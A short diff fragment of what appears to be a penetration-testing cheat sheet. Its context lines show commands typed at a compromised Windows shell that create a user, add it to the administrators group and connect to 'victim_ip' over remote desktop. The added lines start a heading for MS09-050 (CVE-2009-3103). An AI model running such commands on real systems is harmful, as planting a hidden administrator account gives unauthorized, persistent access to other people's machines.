@@ -23,3 +23,5 @@ Exploit
 * C:\WINNT\system32>net user newuser newpass /add
 * C:\WINNT\system32>net localgroup administrators newuser /add
 * rdesktop -u newuser -p newpass victim_ip
+
+## ms09-050 - cve2009-3103
